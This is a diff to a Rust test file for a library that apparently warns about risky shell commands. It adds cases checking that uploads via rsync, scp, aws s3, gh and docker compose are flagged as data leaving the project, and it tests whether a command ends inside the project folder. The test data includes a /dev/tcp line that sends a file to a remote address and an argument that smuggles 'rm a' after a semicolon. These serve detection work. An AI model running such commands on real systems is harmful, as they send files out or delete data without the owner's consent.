@@ -11,6 +11,7 @@ fn place() -> Place {
     Place {
         folder: Some(PathBuf::from("/home/user/project")),
         cwd: None,
+        moved: false,
         home: Some(PathBuf::from("/home/user")),
     }
 }
@@ -311,6 +312,16 @@ fn data_sent_out() {
         ("S", "cat a.txt > /dev/tcp/192.0.2.1/80"),
         ("S", "aws s3 cp a.txt s3://bucket/a"),
         ("S", "rclone copy . remote:backup"),
+        ("S", "rsync -az ./ host.example:www --exclude node_modules"),
+        ("S", "rsync -e 'ssh -p 22' a host.example:b"),
+        ("S", "scp -P 22 a host.example:b -i key"),
+        ("S", "aws --profile p --region r s3 cp a s3://b/a"),
+        ("S", "gh -R a/b pr create"),
+        ("S", "docker compose -f x.yml push"),
+        ("", "scp -P 22 host.example:a ."),
+        ("", "rsync -az --exclude x host.example:a ./"),
+        ("", "docker compose -f push.yml up"),
+        ("", "gh -R a/create pr view"),
         ("S", "npm publish"),
         ("S", "cargo publish -p x"),
         ("S", "docker push example/app"),
@@ -456,4 +467,30 @@ fn separate_arguments_are_one_command() {
     assert_eq!(letters(&found), "D");
     let found = aitvaras_commands::warnings_for_args(&["echo", "x; rm a"], &place());
     assert_eq!(letters(&found), "");
+}
+
+#[test]
+fn where_the_shell_ends() {
+    let folder = std::path::Path::new("/home/user/project");
+    for (moved, command, expected) in [
+        (false, "ls", true),
+        (false, "cd src", false),
+        (false, "cd src && cd ..", true),
+        (false, "(cd src && ls)", true),
+        (false, "cd \"$X\"", false),
+        (false, "cd -", false),
+        (true, "ls", false),
+        (true, "cd ..", false),
+        (true, "cd /home/user/project/", true),
+    ] {
+        let place = Place {
+            moved,
+            ..Place::new(folder)
+        };
+        assert_eq!(
+            aitvaras_commands::ends_in_project(command, &place),
+            expected,
+            "{command}"
+        );
+    }
 }
